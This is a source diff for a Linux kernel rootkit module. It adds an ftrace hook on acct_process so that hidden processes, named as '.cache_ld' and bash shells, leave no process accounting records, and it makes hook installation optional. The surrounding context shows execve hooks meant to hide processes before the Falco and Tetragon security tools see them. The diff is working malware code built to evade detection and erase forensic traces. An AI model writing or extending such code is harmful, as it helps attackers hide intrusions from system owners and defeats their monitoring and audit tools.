@@ -302,6 +302,30 @@ static notrace asmlinkage long hook_execveat(const struct pt_regs *regs)
     execve_precheck_filename((const char __user *)regs->si);
     return orig_execveat(regs);
 }
+/* hook_acct_process — suppress process accounting records for hidden processes.
+ *
+ * acct_process() is called at process exit to write to /var/account/pacct
+ * (if process accounting is enabled via acct(2) syscall).  It goes directly
+ * through the kernel VFS write, bypassing our write() syscall hook.
+ *
+ * Hooking this function ensures hidden processes (.cache_ld, bash shells)
+ * leave NO records in process accounting files even if psacct/acct is enabled.
+ *
+ * acct_process() signature: void acct_process(void) — no args, uses current */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static void (*orig_acct_process)(void) = NULL;
+
+static notrace void hook_acct_process(void)
+{
+    if (!orig_acct_process)
+        return;
+    /* Skip accounting write for hidden processes */
+    if (is_child_of_hidden_process((int)READ_ONCE(current->pid)) ||
+        is_child_of_hidden_process((int)READ_ONCE(current->tgid)))
+        return;   /* silent: no accounting record written */
+    orig_acct_process();
+}
+#endif
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -325,6 +349,9 @@ static struct ftrace_hook hooks[] = {
     /* Pre-hide .cache_ execve before Falco/Tetragon tracepoints fire */
     HOOK("__x64_sys_execve",      hook_execve,       &orig_execve),
     HOOK("__x64_sys_execveat",    hook_execveat,     &orig_execveat),
+    /* Process accounting: skip hidden PIDs. Optional — symbol absent when
+     * CONFIG_BSD_PROCESS_ACCT=n; fh_install_hooks returns non-fatal error. */
+    HOOK("acct_process",          hook_acct_process, &orig_acct_process),
 };
 #else
 /* <4.17: bodies are ftrace-style — registered but inert would crash
@@ -335,7 +362,7 @@ static struct ftrace_hook hooks[0];
 
 notrace int hiding_open_init(void)
 {
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 }
 
 notrace void hiding_open_exit(void)
